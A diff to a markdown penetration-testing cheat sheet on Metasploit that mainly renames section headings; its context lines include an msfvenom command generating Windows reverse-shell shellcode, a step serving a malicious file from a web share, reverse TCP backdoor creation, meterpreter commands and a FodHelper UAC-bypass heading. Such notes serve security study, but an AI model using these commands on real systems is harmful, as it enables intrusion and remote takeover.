@@ -107,7 +107,9 @@ run vnc
 | `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` | Convert assembly language into hex code. |
 | `msfvenom -p windows/shell_reverse_tcp LHOST=[Local IP Address] LPORT=[Listening Port] EXITFUNC=thread -f c -a x86 -b "\x00"` | Generate Windows shell code. |
 
-## General step: Create shikata encoder (Polymorphic XOR Additive Feedback Encoder)
+## General steps
+
+### Create shikata encoder (Polymorphic XOR Additive Feedback Encoder)
 
 - https://github.com/rapid7/metasploit-framework/blob/master/modules/encoders/x86/shikata_ga_nai.rb
 
@@ -131,7 +133,7 @@ cp /home/attacker/Desktop/<malicious file> /var/www/html/share/
 sessions -i 1
 ```
 
-## General step: Create reverse TCP backdoor
+### Create reverse TCP backdoor
 
 ```bash
 # Generate reverse TCP backdoor
@@ -153,7 +155,7 @@ sysinfo
 getuid
 ```
 
-## General step: Bypass Windows UAC protection via the FodHelper Registry Key
+### Bypass Windows UAC protection via the FodHelper Registry Key
 
 ```bash
 # Background the current session.
